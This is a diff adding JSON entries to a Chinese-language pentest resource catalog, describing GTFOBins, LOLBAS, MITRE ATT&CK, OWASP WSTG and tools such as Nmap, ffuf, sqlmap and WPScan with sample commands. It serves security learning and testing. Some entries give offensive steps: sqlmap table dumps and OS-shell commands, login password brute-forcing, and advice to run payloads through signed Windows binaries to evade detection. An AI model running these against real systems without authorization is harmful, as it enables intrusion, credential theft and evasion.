+      ],
+      "paths": [
+        {
+          "name": "GTFOBins（Unix 提权速查库）",
+          "url": "https://gtfobins.github.io/",
+          "covers": [
+            "linux-privesc",
+            "privesc"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "lolbas",
+      "name": "LOLBAS",
+      "url": "https://lolbas-project.github.io",
+      "icon": "lucide:terminal-square",
+      "kind": "knowledge base",
+      "level": "intermediate-advanced",
+      "pricing": "免费且开源。",
+      "summary": "「离地攻击（Living Off The Land）」二进制程序、脚本与动态库名录：系统收录了带有合法签名的 Windows 原生组件，可用于文件下载、代码执行、安全绕过与权限持久化。堪称 Windows 版的 GTFOBins，是免杀对抗与后渗透阶段的核心参考。",
+      "best_for": [
+        "windows-privesc",
+        "privesc",
+        "sandbox-escape"
+      ],
+      "getting_started": [
+        {
+          "title": "按程序名或功能检索",
+          "detail": "直接查询 Windows 原生程序（如 certutil、mshta），或按 Execute、Download、AWL bypass 等功能维度筛选。"
+        },
+        {
+          "title": "查阅滥用命令与映射",
+          "detail": "每条记录都给出了可直接参考的命令行用法及其对应的 MITRE ATT&CK 技术编号。"
+        },
+        {
+          "title": "在目标环境中隐蔽运用",
+          "detail": "优先借用这些具备合法签名的系统程序落地或执行载荷，借此融入正常系统活动以降低暴露风险。"
+        }
+      ],
+      "workflow": [
+        "先明确当前所需的战术动作（下载文件、执行代码或绕过应用白名单）。",
+        "筛选支持该能力且在目标 Windows 版本中实际存在的 LOLBin。",
+        "执行文档收录的命令，并顺手记下其映射的 ATT&CK 技术编号以便归档入报告。",
+        "结合整体离地攻击技战术，最大限度缩减攻防留痕。"
+      ],
+      "tips": [
+        "所有条目均已关联 MITRE ATT&CK，撰写红队演练报告时可直接引用该映射关系。",
+        "不同 Windows 版本预装组件存在差异，执行前请先确认目标机上存在对应程序。",
+        "蓝队与检测工程师同样手握这份清单，高调调用常见 LOLBin 大概率会触发告警监控。"
+      ],
+      "paths": [
+        {
+          "name": "LOLBAS（Windows 离地攻击速查库）",
+          "url": "https://lolbas-project.github.io/",
+          "covers": [
+            "windows-privesc",
+            "privesc"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "mitre-attack",
+      "name": "MITRE ATT&CK",
+      "url": "https://attack.mitre.org",
+      "icon": "lucide:network",
+      "kind": "knowledge base",
+      "level": "all levels",
+      "pricing": "免费。",
+      "summary": "全球通用的攻击者战术与技术（TTPs）知识库，以矩阵形式覆盖企业网络（Enterprise）、移动设备（Mobile）与工控系统（ICS）三大域。可用于统一技术命名、规划红队模拟覆盖面以及体系化构建安全检测规则。",
+      "best_for": [
+        "windows-privesc",
+        "active-directory",
+        "network",
+        "ics-scada",
+        "mobile-android",
+        "cloud"
+      ],
+      "getting_started": [
+        {
+          "title": "理解矩阵核心结构",
+          "detail": "「战术（Tactics）」位于列头，代表攻击意图（从初始访问到最终影响）；单元格内的「技术与子技术（Techniques / Sub-techniques）」则阐明具体实现手段。"
+        },
+        {
+          "title": "浏览攻击矩阵",
+          "detail": "建议从 Enterprise 企业矩阵入手，点开任意战术列即可逐层钻取其下属攻击技术。"
+        },
+        {
+          "title": "细读技术详情页",
+          "detail": "每项技术条目（如 Txxxx）均详列真实攻击过程实例、检测思路与缓解措施。"
+        },
+        {
+          "title": "巧用 ATT&CK Navigator",
+          "detail": "借助 ATT&CK Navigator 创建并着色可视化图层，直观标绘防御检测覆盖度或特定威胁组织的 TTPs 画像。"
+        }
+      ],
+      "workflow": [
+        "将实操执行或监测到的攻击行为精准映射至对应的技术编号（Technique ID）。",
+        "依托技术详情页在进攻视角（过程实例）与防御视角（检测与缓解）之间自由联动。",
+        "构建 Navigator 矩阵图层，持续追踪红队测试覆盖率或 APT 威胁模拟进度。",
+        "在演练与分析报告中规范引用技术编号，让红蓝双方基于同一套通用语言高效协作。"
+      ],
+      "tips": [
+        "只要存在对应的子技术（Sub-technique），务必优先引用子技术编号——它比父技术更精确。",
+        "善用 Navigator 多图层叠加对比，快速评估现有检测能力对特定 APT 组织已知 TTPs 的拦截盲区。",
+        "LOLBAS 与 GTFOBins 均已关联 ATT&CK 技术条目，借此可轻松将零散发现整理为结构化报告。"
+      ],
+      "paths": [
+        {
+          "name": "Enterprise 企业攻击矩阵",
+          "url": "https://attack.mitre.org/matrices/enterprise/",
+          "covers": [
+            "windows-privesc",
+            "active-directory",
+            "network"
+          ]
+        },
+        {
+          "name": "ATT&CK Navigator（矩阵可视化图层工具）",
+          "url": "https://mitre-attack.github.io/attack-navigator/",
+          "covers": [
+            "network",
+            "cloud"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "owasp-wstg",
+      "name": "OWASP WSTG",
+      "url": "https://owasp.org/www-project-web-security-testing-guide/",
+      "icon": "si:owasp",
+      "kind": "knowledge base",
+      "level": "all levels",
+      "pricing": "免费且开源。",
+      "summary": "OWASP Web 安全测试指南（Web Security Testing Guide）：面向 Web 应用安全评估的系统化方法论与测试用例总目。每个测试项均配备唯一且稳定的编号（WSTG-xxxx），确保评估过程可复现、可度量、可交付。",
+      "best_for": [
+        "web",
+        "auth-bypass",
+        "idor",
+        "sqli",
+        "xss",
+        "info-disclosure"
+      ],
+      "getting_started": [
+        {
+          "title": "通览测试方法论",
+          "detail": "WSTG 清晰划分了从信息收集到客户端安全测试的完整评估阶段。"
+        },
+        {
+          "title": "以测试编号作为核查清单",
+          "detail": "每一项具体测试（如身份管理、认证机制、输入校验等）均对应固定的 WSTG 编号及标准执行规程。"
+        },
+        {
+          "title": "按用例步骤系统执行",
+          "detail": "每个测试项页面均载明测试目标、操作步骤与推荐工具，照单逐项对目标系统开展排查即可。"
+        }
+      ],
+      "workflow": [
+        "围绕 WSTG 阶段框架搭建整体渗透评估方案，杜绝遗漏盲区。",
+        "逐一落地相关测试用例，并在每一条漏洞发现旁规范标注对应的 WSTG 编号。",
+        "将测试发现与官方修复建议一一映射，高效产出专业交付报告。",
+        "与 PortSwigger（攻防原理与手法）及 PayloadsAllTheThings（实战载荷库）形成铁三角联动。"
+      ],
+      "tips": [
+        "在报告中标注 WSTG 编号，不仅便于合规审计，也让不同期次的评估结果具备横向可比性。",
+        "把它当作评估覆盖度的「防漏网」，能有效兜住凭经验自由测试时容易跳过的隐蔽检查点。",
+        "OWASP 官网持续维护最新稳定版，实战与引用时请优先采用当前发行版本。"
+      ],
+      "paths": [
+        {
+          "name": "WSTG 最新稳定版指南",
+          "url": "https://owasp.org/www-project-web-security-testing-guide/stable/",
+          "covers": [
+            "web",
+            "auth-bypass",
+            "idor",
+            "info-disclosure"
+          ]
+        }
+      ]
+    }
+  ],
+  "tools": [
+    {
+      "id": "nmap",
+      "name": "Nmap",
+      "url": "https://nmap.org",
+      "icon": "lucide:radar",
+      "category": "recon",
+      "summary": "业界标准的网络端口扫描与服务/版本探测工具，内置脚本引擎（NSE），支持轻量级信息枚举与漏洞检测。",
+      "install": "Arch：`sudo pacman -S nmap`。Kali/Debian：`sudo apt install nmap`。",
+      "basics": [
+        {
+          "title": "快速默认扫描",
+          "command": "nmap <target>"
+        },
+        {
+          "title": "全量 TCP 端口扫描",
+          "command": "nmap -p- --min-rate 1000 -T4 <target>",
+          "note": "先探明全部 65535 个 TCP 端口，再针对开放端口开展深度枚举。"
+        },
+        {
+          "title": "对已发现端口探测服务/版本并运行默认脚本",
+          "command": "nmap -sC -sV -p22,80,443 <target>"
+        },
+        {
+          "title": "全面探测（系统指纹、版本、脚本、路由追踪）",
+          "command": "nmap -A <target>"
+        },
+        {
+          "title": "UDP 扫描（常见高频端口）",
+          "command": "sudo nmap -sU --top-ports 100 <target>"
+        },
+        {
+          "title": "Ping 扫描 / 存活主机发现",
+          "command": "nmap -sn 192.168.56.0/24"
+        },
+        {
+          "title": "按分类运行 NSE 脚本",
+          "command": "nmap --script vuln <target>"
+        },
+        {
+          "title": "保存全部输出格式",
+          "command": "nmap -sCV -oA scan <target>",
+          "note": "-oA 会一次性生成 .nmap、.gnmap 和 .xml 三种格式文件。"
+        },
+        {
+          "title": "跳过主机发现（默认目标存活）",
+          "command": "nmap -Pn <target>",
+          "note": "适用于 ICMP 被过滤、但已确认目标主机在线的场景。"
+        }
+      ],
+      "interfacing": "可通过解析可检索格式（-oG）或 XML（-oX）输出串联后续扫描，也可将 XML 导入其他工具或交由 searchsploit 检索漏洞。NSE 脚本位于 /usr/share/nmap/scripts，按类别（如 auth、vuln、discovery）组织，传参可使用 --script-args。XML 输出既能对接各类报告工具，也可直接导入 Metasploit 数据库。",
+      "docs": [
+        {
+          "name": "Nmap 官方参考手册",
+          "url": "https://nmap.org/book/man.html"
+        },
+        {
+          "name": "NSE 脚本引擎文档",
+          "url": "https://nmap.org/book/nse.html"
+        }
+      ]
+    },
+    {
+      "id": "masscan",
+      "name": "Masscan",
+      "url": "https://github.com/robertdavidgraham/masscan",
+      "icon": "lucide:radar",
+      "category": "recon",
+      "summary": "异步、互联网级高速 TCP 端口扫描器，舍弃了 Nmap 的精细探测深度，换取在超大网段下的极致扫描速度。",
+      "install": "Arch：`sudo pacman -S masscan`。Kali/Debian：`sudo apt install masscan`。",
+      "basics": [
+        {
+          "title": "高速扫描指定网段",
+          "command": "sudo masscan 10.0.0.0/8 -p80,443 --rate 10000"
+        },
+        {
+          "title": "扫描单台主机全端口",
+          "command": "sudo masscan <target> -p0-65535 --rate 5000"
+        },
+        {
+          "title": "输出端口列表供 Nmap 接力扫描",
+          "command": "sudo masscan <target> -p0-65535 --rate 1000 -oL ports.txt"
+        },
+        {
+          "title": "排除指定地址",
+          "command": "sudo masscan 10.0.0.0/8 -p443 --excludefile exclude.txt"
+        },
+        {
+          "title": "抓取服务 Banner（能力有限）",
+          "command": "sudo masscan <target> -p80 --banners"
+        }
+      ],
+      "interfacing": "典型用法是先由 Masscan 高速筛出开放端口，再交由 Nmap -sCV 做精细化枚举。运行需要 root 权限或 CAP_NET_RAW 能力。请审慎调节 --rate 发包速率——过高容易丢包漏报，甚至干扰网络正常运行。支持通过 --range 或文件读入目标。",
+      "docs": [
+        {
+          "name": "README / 使用说明",
+          "url": "https://github.com/robertdavidgraham/masscan"
+        }
+      ]
+    },
+    {
+      "id": "rustscan",
+      "name": "RustScan",
+      "url": "https://github.com/RustScan/RustScan",
+      "icon": "si:rust",
+      "category": "recon",
+      "summary": "极速端口扫描器，数秒内即可扫出开放端口，并自动交由 Nmap 接力完成服务枚举。",
+      "install": "Arch：`sudo pacman -S rustscan`（另提供 Docker 镜像及 cargo 安装方式）。",
+      "basics": [
+        {
+          "title": "扫描并自动调用 Nmap",
+          "command": "rustscan -a <target> -- -sCV"
+        },
+        {
+          "title": "全端口扫描并调大并发批次",
+          "command": "rustscan -a <target> -b 2000 --range 1-65535"
+        },
+        {
+          "title": "扫描多台主机",
+          "command": "rustscan -a 10.10.10.1,10.10.10.2"
+        },
+        {
+          "title": "透传参数给 Nmap",
+          "command": "rustscan -a <target> -- -A -oA scan"
+        }
+      ],
+      "interfacing": "`--` 之后的所有参数都会原封不动透传给 Nmap，因此 RustScan 实质上相当于 Nmap 枚举流程的高速前端。在限制文件描述符上限的系统上可按需调整 --ulimit。配置文件位于 ~/.rustscan.toml。",
+      "docs": [
+        {
+          "name": "RustScan 官方 Wiki",
+          "url": "https://github.com/RustScan/RustScan/wiki"
+        }
+      ]
+    },
+    {
+      "id": "ffuf",
+      "name": "ffuf",
+      "url": "https://github.com/ffuf/ffuf",
+      "icon": "lucide:scan-search",
+      "category": "web",
+      "summary": "高速 Web 模糊测试工具，借助 FUZZ 占位符高效完成目录/内容发现、参数模糊测试、虚拟主机爆破与认证测试。",
+      "install": "Arch：`yay -S ffuf`（AUR）或 `go install github.com/ffuf/ffuf/v2@latest`。Kali/Debian：`sudo apt install ffuf`。",
+      "basics": [
+        {
+          "title": "目录与文件发现",
+          "command": "ffuf -u http://<target>/FUZZ -w /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt"
+        },
+        {
+          "title": "按扩展名匹配",
+          "command": "ffuf -u http://<target>/FUZZ -w wordlist.txt -e .php,.txt,.bak"
+        },
+        {
+          "title": "虚拟主机（Vhost）模糊测试",
+          "command": "ffuf -u http://<target>/ -H 'Host: FUZZ.<target>' -w subdomains.txt -fs 0"
+        },
+        {
+          "title": "GET 参数发现",
+          "command": "ffuf -u 'http://<target>/page?FUZZ=1' -w params.txt -fw 42"
+        },
+        {
+          "title": "POST 请求体 / 登录接口模糊测试",
+          "command": "ffuf -u http://<target>/login -X POST -d 'user=admin&pass=FUZZ' -w rockyou.txt -fc 401"
+        },
+        {
+          "title": "按状态码、响应大小、词数、行数过滤或匹配",
+          "command": "ffuf -u http://<target>/FUZZ -w wl.txt -mc 200,301 -fs 1234"
+        },
+        {
+          "title": "递归扫描",
+          "command": "ffuf -u http://<target>/FUZZ -w wl.txt -recursion -recursion-depth 2"
+        }
+      ],
+      "interfacing": "可使用 -fc/-fs/-fw/-fl 滤除噪声、-mc 精准匹配，并配合 -ac 开启自动校准过滤。使用 -o out.json -of json 导出 JSON 便于对接其他工具；通过 `-x http://127.0.0.1:8080` 可将流量转发至 Burp。字典方面通常首选 SecLists。",
+      "docs": [
+        {
+          "name": "ffuf 官方 Wiki",
+          "url": "https://github.com/ffuf/ffuf/wiki"
+        }
+      ]
+    },
+    {
+      "id": "feroxbuster",
+      "name": "feroxbuster",
+      "url": "https://github.com/epi052/feroxbuster",
+      "icon": "lucide:folder-search",
+      "category": "web",
+      "summary": "基于 Rust 编写的高速递归内容发现工具，内置智能递归策略，并支持从响应内容中自动提取链接。",
+      "install": "Arch：`yay -S feroxbuster`（AUR，另提供 feroxbuster-bin）。Kali/Debian：`sudo apt install feroxbuster`。",
+      "basics": [
+        {
+          "title": "递归扫描",
+          "command": "feroxbuster -u http://<target>"
+        },
+        {
+          "title": "指定字典与文件扩展名",
+          "command": "feroxbuster -u http://<target> -w /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt -x php,txt,html"
+        },
+        {
+          "title": "按状态码 / 响应大小 / 词数过滤",
+          "command": "feroxbuster -u http://<target> -C 404,403 -S 0"
+        },
+        {
+          "title": "控制递归深度",
+          "command": "feroxbuster -u http://<target> --depth 2"
+        },
+        {
+          "title": "从响应中提取链接",
+          "command": "feroxbuster -u http://<target> --extract-links"
+        }
+      ],
+      "interfacing": "支持通过配置文件（ferox-config.toml）持久化默认参数，可用 --resume-from 断点续扫，亦可通过 --proxy http://127.0.0.1:8080 挂接代理。使用 -o 保存结果以便后续解析，且默认自动过滤泛解析（Wildcard）响应。",
+      "docs": [
+        {
+          "name": "feroxbuster 官方文档",
+          "url": "https://epi052.github.io/feroxbuster-docs/"
+        }
+      ]
+    },
+    {
+      "id": "gobuster",
+      "name": "Gobuster",
+      "url": "https://github.com/OJ/gobuster",
+      "icon": "si:go",
+      "category": "web",
+      "summary": "专为目录/文件、DNS 子域名、虚拟主机与 S3 存储桶打造的爆破工具，按目标类型划分独立工作模式。",
+      "install": "Arch：`sudo pacman -S gobuster`。Kali/Debian：`sudo apt install gobuster`。",
+      "basics": [
+        {
+          "title": "目录爆破模式",
+          "command": "gobuster dir -u http://<target> -w /usr/share/seclists/Discovery/Web-Content/directory-list-2.3-medium.txt"
+        },
+        {
+          "title": "指定扩展名并过滤状态码",
+          "command": "gobuster dir -u http://<target> -w wl.txt -x php,txt -b 404,403"
+        },
+        {
+          "title": "DNS 子域名爆破模式",
+          "command": "gobuster dns -d <domain> -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt"
+        },
+        {
+          "title": "虚拟主机（Vhost）模式",
+          "command": "gobuster vhost -u http://<target> -w subdomains.txt --append-domain"
+        },
+        {
+          "title": "经由代理发送请求",
+          "command": "gobuster dir -u http://<target> -w wl.txt --proxy http://127.0.0.1:8080"
+        }
+      ],
+      "interfacing": "根据目标选择对应模式（dir/dns/vhost/s3/fuzz），并用 -o 将结果写入文件。相比 ffuf 更轻量简洁，但用于常规爆破场景依然高速可靠，常与 SecLists 字典配合使用。",
+      "docs": [
+        {
+          "name": "Gobuster README 说明",
+          "url": "https://github.com/OJ/gobuster"
+        }
+      ]
+    },
+    {
+      "id": "burpsuite",
+      "name": "Burp Suite",
+      "url": "https://portswigger.net/burp",
+      "icon": "si:burpsuite",
+      "category": "web",
+      "summary": "业界标准的 Web 拦截代理与安全测试平台：支持拦截、重放、模糊测试及分析 HTTP(S) 流量，并拥有丰富的插件生态。",
+      "install": "Arch：`yay -S burpsuite`（AUR）或前往 PortSwigger 官网下载安装程序。Kali/Debian：系统已预装（`burpsuite`）。",
+      "basics": [
+        {
+          "title": "代理监听器",
+          "command": "# default listener 127.0.0.1:8080",
+          "note": "将浏览器（或 ffuf -x）指向此地址，并安装 Burp 的 CA 证书以解密 HTTPS 流量。"
+        },
+        {
+          "title": "拦截并篡改请求",
+          "command": "# Proxy > Intercept is on; forward/drop/edit each request"
+        },
+        {
+          "title": "重放请求",
+          "command": "# Right-click > Send to Repeater, then edit and Send"
+        },
+        {
+          "title": "对参数执行模糊测试",
+          "command": "# Send to Intruder, set payload positions, choose payload set"
+        },
+        {
+          "title": "数据编解码",
+          "command": "# Decoder / Inspector for URL, base64, hex, hashing"
+        }
+      ],
+      "interfacing": "浏览器或命令行工具均可经由 127.0.0.1:8080 代理；设置 `export HTTP_PROXY=http://127.0.0.1:8080 HTTPS_PROXY=http://127.0.0.1:8080` 即可引导其他客户端走代理。安装 Burp 的 CA 证书后即可拦截 TLS 流量。可通过 BApp Store 及 Montoya API（Java）或 Python 插件扩展功能；使用内置 Chromium 浏览器还能省去宿主机代理配置。",
+      "docs": [
+        {
+          "name": "Burp 官方文档",
+          "url": "https://portswigger.net/burp/documentation"
+        }
+      ]
+    },
+    {
+      "id": "zap-caido",
+      "name": "OWASP ZAP / Caido",
+      "url": "https://www.zaproxy.org",
+      "icon": "si:owasp",
+      "category": "web",
+      "summary": "Burp Suite 的两大强力替代方案：OWASP ZAP 是免费开源的拦截代理与主动扫描器；Caido 则是基于 Rust 构建的现代化高速代理，交互流清爽利落。",
+      "install": "ZAP —— Arch：`sudo pacman -S zaproxy`；Kali/Debian：`sudo apt install zaproxy`。Caido —— 前往 caido.io 下载，或执行 `yay -S caido-desktop`（AUR）。",
+      "basics": [
+        {
+          "title": "ZAP 自动化扫描（无头模式）",
+          "command": "zap.sh -cmd -quickurl http://<target> -quickout /tmp/zap.html"
+        },
+        {
+          "title": "ZAP 代理监听器",
+          "command": "# default 127.0.0.1:8080, import the ZAP root CA for HTTPS"
+        },
+        {
+          "title": "ZAP 爬虫与主动扫描",
+          "command": "# right-click site > Attack > Spider, then Active Scan"
+        },
+        {
+          "title": "Caido —— 启动并配置浏览器代理",
+          "command": "# Caido proxy defaults to 127.0.0.1:8080; use its Replay tab like Burp Repeater"
+        }
+      ],
+      "interfacing": "ZAP 提供完整的 REST API 与 `zap.sh -daemon` 守护模式以支持 CI 自动化，并可通过插件市场扩展功能；Caido 则内置 Workflow 工作流/插件体系，支持本地或远端实例模式。二者与 Burp 一样属于中间人代理——将客户端指向 127.0.0.1:8080 并信任对应 CA 证书即可。",
+      "docs": [
+        {
+          "name": "ZAP 官方文档",
+          "url": "https://www.zaproxy.org/docs/"
+        },
+        {
+          "name": "Caido 官方文档",
+          "url": "https://docs.caido.io/"
+        }
+      ]
+    },
+    {
+      "id": "sqlmap",
+      "name": "sqlmap",
+      "url": "https://sqlmap.org",
+      "icon": "lucide:database",
+      "category": "web",
+      "summary": "自动化 SQL 注入检测与利用工具，广泛支持各类数据库管理系统，覆盖布尔/时间盲注直至全库拖取与获取操作系统 Shell。",
+      "install": "Arch：`sudo pacman -S sqlmap`。Kali/Debian：`sudo apt install sqlmap`。",
+      "basics": [
+        {
+          "title": "检测 URL 参数",
+          "command": "sqlmap -u 'http://<target>/item?id=1' --batch"
+        },
+        {
+          "title": "加载 Burp 导出的请求文件",
+          "command": "sqlmap -r request.txt --batch",
+          "note": "先在 Burp 中捕获并保存请求，再交由 sqlmap 针对可注入参数发起检测。"
+        },
+        {
+          "title": "枚举数据库列表",
+          "command": "sqlmap -r request.txt --dbs"
+        },
+        {
+          "title": "拖取指定数据表",
+          "command": "sqlmap -r request.txt -D <db> -T users --dump"
+        },
+        {
+          "title": "指定参数深度检测",
+          "command": "sqlmap -u '<url>' -p id --level 5 --risk 3"
+        },
+        {
+          "title": "获取操作系统 Shell（视权限与环境而定）",
+          "command": "sqlmap -r request.txt --os-shell"
+        },
+        {
+          "title": "经由 Burp 代理转发流量",
+          "command": "sqlmap -r request.txt --proxy http://127.0.0.1:8080"
+        }
+      ],
+      "interfacing": "建议直接传入由 Burp 捕获的原始请求文件（-r），以确保请求头与 Cookie 完整无误。可通过 --level 与 --risk 扩大检测覆盖面，用 --technique 限定注入技术类型，配合 --tamper 加载 WAF 绕过脚本。切忌默认直接拉满 --level 5 --risk 3——既会产生大量告警噪声，也会大幅拖慢速度。",
+      "docs": [
+        {
+          "name": "sqlmap 官方使用指南",
+          "url": "https://github.com/sqlmapproject/sqlmap/wiki/Usage"
+        }
+      ]
+    },
+    {
+      "id": "nuclei",
+      "name": "Nuclei",
+      "url": "https://github.com/projectdiscovery/nuclei",
+      "icon": "lucide:target",
+      "category": "web",
+      "summary": "ProjectDiscovery 出品的模板驱动型漏洞扫描器，依托庞大的社区维护 YAML 模板库，可高效检测各类 CVE、错误配置与敏感信息暴露。",
+      "install": "Arch：`yay -S nuclei` 或 `nuclei-bin`（AUR）；亦可运行 `go install github.com/projectdiscovery/nuclei/v3/cmd/nuclei@latest`。",
+      "basics": [
+        {
+          "title": "更新漏洞模板库",
+          "command": "nuclei -update-templates"
+        },
+        {
+          "title": "扫描单个目标",
+          "command": "nuclei -u https://<target>"
+        },
+        {
+          "title": "批量扫描主机列表",
+          "command": "nuclei -l hosts.txt"
+        },
+        {
+          "title": "按标签与风险等级定向扫描",
+          "command": "nuclei -u https://<target> -tags cve -severity critical,high"
+        },
+        {
+          "title": "指定单个模板或模板目录",
+          "command": "nuclei -u https://<target> -t http/cves/"
+        },
+        {
+          "title": "导出 JSONL 便于管道联动",
+          "command": "nuclei -l hosts.txt -jsonl -o results.jsonl"
+        }
+      ],
+      "interfacing": "管道衔接极为顺畅：`subfinder -d example.com | httpx | nuclei`。JSONL 输出（-jsonl）可直接对接监控看板与研判脚本，也可编写自定义 YAML 模板以覆盖特定业务检测。面对真实目标时，请严格遵守授权范围并合理配置限速（-rl）。",
+      "docs": [
+        {
+          "name": "Nuclei 官方文档",
+          "url": "https://docs.projectdiscovery.io/tools/nuclei/overview"
+        }
+      ]
+    },
+    {
+      "id": "httpx",
+      "name": "httpx",
+      "url": "https://github.com/projectdiscovery/httpx",
+      "icon": "lucide:globe",
+      "category": "recon",
+      "summary": "ProjectDiscovery 出品的高速多功能 HTTP 探测工具：可针对大规模主机列表快速识别存活 Web 服务、页面标题、状态码及技术栈指纹。",
+      "install": "Arch：`yay -S httpx-bin`（AUR）；亦可运行 `go install github.com/projectdiscovery/httpx/cmd/httpx@latest`。",
+      "basics": [
+        {
+          "title": "探测主机列表存活状态",
+          "command": "httpx -l hosts.txt"
+        },
+        {
+          "title": "输出状态码、标题与技术指纹",
+          "command": "httpx -l hosts.txt -sc -title -tech-detect"
+        },
+        {
+          "title": "跟随重定向并显示响应长度",
+          "command": "httpx -l hosts.txt -fr -cl"
+        },
+        {
+          "title": "按状态码筛选",
+          "command": "httpx -l hosts.txt -mc 200,302"
+        },
+        {
+          "title": "导出 JSON 结果",
+          "command": "httpx -l hosts.txt -json -o live.json"
+        }
+      ],
+      "interfacing": "ProjectDiscovery 侦察流水线的核心枢纽：`subfinder -d example.com | httpx -silent | nuclei`。注意避免与 Python 的 httpx 库重名冲突——此处指的是 Go 编写的 Web 探测工具。可将筛选出的存活主机继续送入截图工具或漏洞扫描器。",
+      "docs": [
+        {
+          "name": "httpx 官方文档",
+          "url": "https://docs.projectdiscovery.io/tools/httpx/overview"
+        }
+      ]
+    },
+    {
+      "id": "subfinder",
+      "name": "subfinder",
+      "url": "https://github.com/projectdiscovery/subfinder",
+      "icon": "lucide:globe",
+      "category": "recon",
+      "summary": "被动子域名枚举工具，通过配置各类在线情报源的 API Key 聚合海量域名资产。",
+      "install": "Arch：`yay -S subfinder` 或 `subfinder-bin`（AUR）；亦可运行 `go install github.com/projectdiscovery/subfinder/v2/cmd/subfinder@latest`。",
+      "basics": [
+        {
+          "title": "枚举单个主域名的子域名",
+          "command": "subfinder -d example.com"
+        },
+        {
+          "title": "静默输出以便管道联动",
+          "command": "subfinder -d example.com -silent"
+        },
+        {
+          "title": "批量枚举多个域名",
+          "command": "subfinder -dL domains.txt -o subs.txt"
+        },
+        {
+          "title": "启用全部数据源进行枚举",
+          "command": "subfinder -d example.com -all"
+        }
+      ],
+      "interfacing": "在 $HOME/.config/subfinder/provider-config.yaml 中填入 API Key 即可解锁更多情报源，输出结果可直接通过管道送入 httpx 与 nuclei。因仅做被动收集，如需更全面覆盖，建议结合主动解析（dnsx）与字典爆破。",
+      "docs": [
+        {
+          "name": "subfinder 官方文档",
+          "url": "https://docs.projectdiscovery.io/tools/subfinder/overview"
+        }
+      ]
+    },
+    {
+      "id": "amass",
+      "name": "OWASP Amass",
+      "url": "https://github.com/owasp-amass/amass",
+      "icon": "lucide:network",
+      "category": "recon",
+      "summary": "深度攻击面测绘与资产发现工具，融合被动情报源与主动 DNS 探测技术，完整勾勒目标组织的网络资产图谱。",
+      "install": "Arch：`yay -S amass`（AUR）；或运行 `go install github.com/owasp-amass/amass/v4/...@master`。Kali/Debian：`sudo apt install amass`。",
+      "basics": [
+        {
+          "title": "被动枚举",
+          "command": "amass enum -passive -d example.com"
+        },
+        {
+          "title": "主动枚举",
+          "command": "amass enum -active -d example.com"
+        },
+        {
+          "title": "子域名字典爆破",
+          "command": "amass enum -brute -d example.com"
+        },
+        {
+          "title": "查询本地资产图数据库",
+          "command": "amass db -names -d example.com"
+        }
+      ],
+      "interfacing": "扫描结果持久化存于本地图数据库，可随时通过 `amass db` 检索。在 config.yaml 中可配置数据源与 API Key。相比 subfinder 更厚重、耗时更长，但资产覆盖面更广；需要保持隐蔽时请使用被动模式。",
+      "docs": [
+        {
+          "name": "Amass 用户指南",
+          "url": "https://github.com/owasp-amass/amass/blob/master/doc/user_guide.md"
+        }
+      ]
+    },
+    {
+      "id": "whatweb",
+      "name": "WhatWeb",
+      "url": "https://github.com/urbanadventurer/WhatWeb",
+      "icon": "lucide:globe",
+      "category": "recon",
+      "summary": "Web 技术栈指纹识别工具，可依据 HTTP 响应精准辨识目标所用的 CMS、开发框架、服务器组件、统计分析服务及具体版本。",
+      "install": "Arch：`yay -S whatweb`（AUR）。Kali/Debian：`sudo apt install whatweb`。",
+      "basics": [
+        {
+          "title": "识别单个站点指纹",
+          "command": "whatweb http://<target>"
+        },
+        {
+          "title": "调高探测强度（详细/激进模式）",
+          "command": "whatweb -a 3 http://<target>"
+        },
+        {
+          "title": "批量扫描目标列表",
+          "command": "whatweb -i hosts.txt"
+        },
+        {
+          "title": "以 JSON 格式记录结果",
+          "command": "whatweb --log-json=out.json http://<target>"
+        }
+      ],
+      "interfacing": "探测强度（-a 1..4）用于在隐蔽性与识别深度间权衡，3 级及以上会发送额外探针请求。JSON/XML 日志便于汇入资产台账。非常适合作为前期快速摸底，再据此选用专属工具（例如识别出 WordPress 后转用 wpscan）。",
+      "docs": [
+        {
+          "name": "WhatWeb README 说明",
+          "url": "https://github.com/urbanadventurer/WhatWeb"
+        }
+      ]
+    },
+    {
+      "id": "nikto",
+      "name": "Nikto",
+      "url": "https://github.com/sullo/nikto",
+      "icon": "lucide:bug",
+      "category": "web",
+      "summary": "经典 Web 服务器漏洞扫描器，可快速排查危险文件、过时组件、配置失误与常见安全隐患。流量动静较大，但胜在初筛迅速。",
+      "install": "Arch：`sudo pacman -S nikto`。Kali/Debian：`sudo apt install nikto`。",
+      "basics": [
+        {
+          "title": "基础扫描",
+          "command": "nikto -h http://<target>"
+        },
+        {
+          "title": "指定端口与 SSL",
+          "command": "nikto -h <target> -p 443 -ssl"
+        },
+        {
+          "title": "自定义检测类别",
+          "command": "nikto -h http://<target> -Tuning 123b"
+        },
+        {
+          "title": "导出扫描报告",
+          "command": "nikto -h http://<target> -o report.html -Format htm"
+        },
+        {
+          "title": "经由代理扫描",
+          "command": "nikto -h http://<target> -useproxy http://127.0.0.1:8080"
+        }
+      ],
+      "interfacing": "可通过 -useproxy 将流量转发至 Burp 以便留存记录和复现排查，用 -Tuning 指定需执行的检测类别。扫描噪声极大，不适用于隐蔽测试，但在 CTF、实验靶机和快速基线排查中颇为顺手。",
+      "docs": [
+        {
+          "name": "Nikto 官方 Wiki",
+          "url": "https://github.com/sullo/nikto/wiki"
+        }
+      ]
+    },
+    {
+      "id": "wpscan",
+      "name": "WPScan",
+      "url": "https://github.com/wpscanteam/wpscan",
+      "icon": "si:wordpress",
+      "category": "web",
+      "summary": "专用于 WordPress 的安全扫描器，支持枚举插件、主题、用户及已知漏洞，并可接入可选的漏洞数据库 API。",
+      "install": "Arch：`yay -S wpscan`（AUR，Ruby gem）。Kali / Debian：`sudo apt install wpscan` 或 `gem install wpscan`。",
+      "basics": [
+        {
+          "title": "枚举插件、主题与用户",
+          "command": "wpscan --url http://<target> -e ap,at,u"
+        },
+        {
+          "title": "激进模式探测插件",
+          "command": "wpscan --url http://<target> -e ap --plugins-detection aggressive"
+        },
+        {
+          "title": "调用漏洞库 API 扫描",
+          "command": "wpscan --url http://<target> --api-token <TOKEN>"
+        },
+        {
+          "title": "针对指定用户进行密码爆破",
+          "command": "wpscan --url http://<target> -U admin -P /usr/share/wordlists/rockyou.txt"
+        }
+      ],
